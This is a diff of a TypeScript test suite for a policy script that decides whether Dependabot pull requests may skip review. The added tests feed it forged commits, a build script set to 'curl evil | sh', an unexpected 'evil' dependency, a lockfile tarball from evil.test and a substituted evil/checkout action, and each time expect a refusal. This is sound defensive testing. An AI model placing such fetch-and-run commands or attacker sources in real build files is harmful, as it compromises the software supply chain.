@@ -16,17 +16,20 @@ const policy = new AsyncFunction('github', 'context', 'core', scriptLines.join('
 
 const DEPENDABOT = { login: 'dependabot[bot]', id: 49699333, type: 'Bot' };
 const HEAD = 'a'.repeat(40);
+const BASE = 'b'.repeat(40);
 const REPO = { full_name: 'hacker1db/Web-NewsLetter' };
 type Pr = {
 	number: number;
 	user: { login: string; id: number; type: string };
 	body: string;
 	head: { sha: string; ref: string; repo: { full_name: string } };
+	base?: { sha: string };
 };
 type Commit = {
+	committer?: { login: string; id: number };
 	sha: string;
 	author: { id: number; login?: string };
-	commit: { verification: { verified: boolean } };
+	commit: { verification: { verified: boolean; reason?: string } };
 };
 type File = { filename: string; status: string; patch: string };
 type Run = { head_sha: string; conclusion: string };
@@ -37,6 +40,7 @@ let state: {
 	issues: Record<number, object>;
 	parents: Record<number, number>;
 	runs: Record<number, Run>;
+	packageJson: Record<string, object>;
 };
 let failed: string | null;
 
@@ -46,24 +50,50 @@ function botPr(overrides: Partial<Pr> = {}): Pr {
 		user: DEPENDABOT,
 		body: 'Bumps x.',
 		head: { sha: HEAD, ref: 'dependabot/npm_and_yarn/vite-9.0.0', repo: REPO },
+		base: { sha: BASE },
 		...overrides
 	};
 }
-const verifiedCommit = {
+const verifiedCommit: Commit = {
 	sha: HEAD,
 	author: { id: DEPENDABOT.id, login: DEPENDABOT.login },
-	commit: { verification: { verified: true } }
+	committer: { login: 'web-flow', id: 19864447 },
+	commit: { verification: { verified: true, reason: 'valid' } }
 };
+const basePackage = {
+	name: 'app',
+	scripts: { build: 'vite build' },
+	dependencies: { resend: '^4.0.0' },
+	devDependencies: { vite: '^8.0.0' }
+};
+const SHA_A = 'ed597411d8f924073f98dfc5c65a23a2325f34cd';
+const SHA_B = '3a2844b7e9c422d3c10d287c895573f7108da1b3';
+const actionPatch = (from: string, to: string) =>
+	`@@ -1 +1 @@
+-      - uses: ${from}
++      - uses: ${to}
+         with:`;
 
 beforeEach(() => {
 	failed = null;
 	state = {
 		pr: botPr(),
 		commits: [verifiedCommit],
-		files: [{ filename: 'pnpm-lock.yaml', status: 'modified', patch: '-a\n+b' }],
+		files: [
+			{ filename: 'package.json', status: 'modified', patch: '-x\n+y' },
+			{
+				filename: 'pnpm-lock.yaml',
+				status: 'modified',
+				patch: '-  resend@4.0.0:\n+  resend@6.51.2:\n+    resolution: {integrity: sha512-abc}'
+			}
+		],
 		issues: {},
 		parents: {},
-		runs: {}
+		runs: {},
+		packageJson: {
+			[BASE]: basePackage,
+			[HEAD]: { ...basePackage, dependencies: { resend: '^6.51.2' } }
+		}
 	};
 });
 
@@ -98,6 +128,11 @@ async function run() {
 				}),
 				getComment: async () => ({ data: {} })
 			},
+			repos: {
+				getContent: async ({ ref }: { ref: string }) => ({
+					data: { content: Buffer.from(JSON.stringify(state.packageJson[ref])).toString('base64') }
+				})
+			},
 			actions: {
 				getWorkflowRun: async ({ run_id }: { run_id: number }) => ({
 					data: state.runs[run_id] ?? {}
@@ -130,6 +165,79 @@ it('passes a verified Dependabot action bump that changes only uses: lines', asy
 });
 
 it.each([
+	[
+		'a self-signed commit authored as the bot email (human committer)',
+		() => {
+			state.commits = [{ ...verifiedCommit, committer: { login: 'mallory', id: 5 } }];
+		},
+		'not a GitHub-signed dependabot[bot] commit'
+	],
+	[
+		'a commit whose signature reason is not valid',
+		() => {
+			state.commits = [
+				{ ...verifiedCommit, commit: { verification: { verified: true, reason: 'unknown_key' } } }
+			];
+		},
+		'not a GitHub-signed dependabot[bot] commit'
+	],
+	[
+		'a package.json script change',
+		() => {
+			state.packageJson[HEAD] = { ...basePackage, scripts: { build: 'curl evil | sh' } };
+		},
+		'fields other than dependency versions'
+	],
+	[
+		'a package.json new dependency',
+		() => {
+			state.packageJson[HEAD] = {
+				...basePackage,
+				dependencies: { resend: '^4.0.0', evil: '1.0.0' }
+			};
+		},
+		'adds or removes packages'
+	],
+	[
+		'a lockfile tarball source',
+		() => {
+			state.files[1].patch = '+    resolution: {tarball: https://evil.test/x.tgz}';
+		},
+		'non-registry source'
+	],
+	[
+		'a lockfile diff too large to inspect',
+		() => {
+			delete (state.files[1] as Partial<File>).patch;
+		},
+		'too large to inspect'
+	],
+	[
+		'an action substituted for another',
+		() => {
+			state.files = [
+				{
+					filename: '.github/workflows/ci.yml',
+					status: 'modified',
+					patch: actionPatch(`actions/checkout@${SHA_A}`, `evil/checkout@${SHA_B}`)
+				}
+			];
+		},
+		'replaces actions/checkout with evil/checkout'
+	],
+	[
+		'an action pin downgraded to a tag',
+		() => {
+			state.files = [
+				{
+					filename: '.github/workflows/ci.yml',
+					status: 'modified',
+					patch: actionPatch(`actions/checkout@${SHA_A}`, 'actions/checkout@v7')
+				}
+			];
+		},
+		'not a full commit SHA'
+	],
 	[
 		'an impostor login with a different id',
 		() => {
@@ -167,14 +275,14 @@ it.each([
 				commit: { verification: { verified: true } }
 			});
 		},
-		'not a verified dependabot[bot] commit'
+		'not a GitHub-signed dependabot[bot] commit'
 	],
 	[
 		'an unsigned commit',
 		() => {
 			state.commits = [{ ...verifiedCommit, commit: { verification: { verified: false } } }];
 		},
-		'not a verified dependabot[bot] commit'
+		'not a GitHub-signed dependabot[bot] commit'
 	],
 	[
 		'a source file change',
@@ -203,7 +311,7 @@ it.each([
 				{ filename: '.github/workflows/new.yml', status: 'added', patch: '+      - uses: a/b@v1' }
 			];
 		},
-		'outside the files'
+		'is added; only modified files are allowed'
 	]
 ])('refuses the exemption for %s', async (_name, mutate, reason) => {
 	mutate();
